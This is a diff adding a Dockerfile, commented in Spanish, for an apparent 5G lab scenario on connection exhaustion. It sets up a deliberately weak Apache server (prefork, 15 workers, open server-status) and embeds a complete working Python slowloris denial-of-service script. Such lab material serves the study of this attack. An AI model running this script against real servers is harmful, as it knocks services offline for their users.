@@ -1,0 +1,116 @@
+# syntax=docker/dockerfile:1
+# Imagen de utilidades del escenario 07. Hace de dos cosas:
+#   1. Servidor Apache (MPM prefork, pocos workers) como servicio de la red de
+#      datos, victima del ataque.
+#   2. Caja de herramientas (curl, python3, tcpdump) y portadora del slowloris,
+#      para lanzar cliente, atacante y captura como contenedores que comparten
+#      la pila de red del terminal o del UPF, sin instalar nada en esos.
+#
+# Autocontenida: configuracion y slowloris van escritos aqui dentro.
+#
+# Construir:
+#   docker build -t local/apache-lab:latest \
+#     -f escenarios/07-exhaucion-conexiones/Dockerfile.apache \
+#     escenarios/07-exhaucion-conexiones
+FROM ubuntu:22.04
+
+RUN apt-get update && apt-get install -y --no-install-recommends \
+        apache2 curl iproute2 tcpdump python3 ca-certificates \
+    && rm -rf /var/lib/apt/lists/*
+
+# MPM prefork (un proceso por conexion: lo que slowloris agota) + modulo de estado.
+RUN a2dismod mpm_event  >/dev/null 2>&1 || true; \
+    a2enmod  mpm_prefork >/dev/null 2>&1 || true; \
+    a2enmod  status      >/dev/null 2>&1 || true
+
+RUN cat > /etc/apache2/conf-enabled/slowloris.conf <<'EOF'
+<IfModule mpm_prefork_module>
+    StartServers            2
+    MinSpareServers         2
+    MaxSpareServers         5
+    MaxRequestWorkers       15
+    MaxConnectionsPerChild  0
+</IfModule>
+
+Timeout 30
+
+<IfModule mod_status.c>
+    ExtendedStatus On
+    <Location /server-status>
+        SetHandler server-status
+        Require all granted
+    </Location>
+</IfModule>
+EOF
+
+RUN cat > /var/www/html/index.html <<'EOF'
+<html><head><title>Servidor de datos</title></head>
+<body><h1>Servidor de datos del laboratorio 5G</h1>
+<p>Pagina de prueba. Si la ves, el servicio responde.</p></body></html>
+EOF
+
+# Slowloris (biblioteca estandar). Se ejecuta compartiendo la red del terminal.
+RUN cat > /slowloris.py <<'EOF'
+#!/usr/bin/env python3
+import socket, time, sys, argparse, random
+ap = argparse.ArgumentParser(description="Slowloris (laboratorio)")
+ap.add_argument("host")
+ap.add_argument("-p", "--port", type=int, default=80)
+ap.add_argument("-n", "--sockets", type=int, default=200)
+ap.add_argument("-i", "--interval", type=int, default=15)
+ap.add_argument("-t", "--duration", type=int, default=0)
+args = ap.parse_args()
+
+def abrir():
+    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    s.settimeout(4)
+    try:
+        s.connect((args.host, args.port))
+        s.send("GET /?{} HTTP/1.1\r\n".format(random.randint(0, 99999)).encode())
+        s.send("Host: {}\r\n".format(args.host).encode())
+        s.send(b"User-Agent: lab-slowloris\r\n")
+        s.send(b"Accept-language: es-ES,es\r\n")
+        return s
+    except Exception:
+        try: s.close()
+        except Exception: pass
+        return None
+
+print("[slowloris] abriendo {} conexiones a {}:{}".format(args.sockets, args.host, args.port), flush=True)
+socks = []
+for _ in range(args.sockets):
+    s = abrir()
+    if s: socks.append(s)
+print("[slowloris] conexiones vivas al inicio: {}".format(len(socks)), flush=True)
+
+t0 = time.time()
+try:
+    while True:
+        vivas = []
+        for s in socks:
+            try:
+                s.send("X-a: {}\r\n".format(random.randint(0, 99999)).encode())
+                vivas.append(s)
+            except Exception:
+                try: s.close()
+                except Exception: pass
+        socks = vivas
+        while len(socks) < args.sockets:
+            s = abrir()
+            if s: socks.append(s)
+            else: break
+        print("[slowloris] conexiones vivas: {}".format(len(socks)), flush=True)
+        if args.duration and (time.time() - t0) >= args.duration:
+            break
+        time.sleep(args.interval)
+except KeyboardInterrupt:
+    pass
+finally:
+    for s in socks:
+        try: s.close()
+        except Exception: pass
+    print("[slowloris] fin", flush=True)
+EOF
+
+EXPOSE 80
+CMD ["apachectl", "-D", "FOREGROUND"]
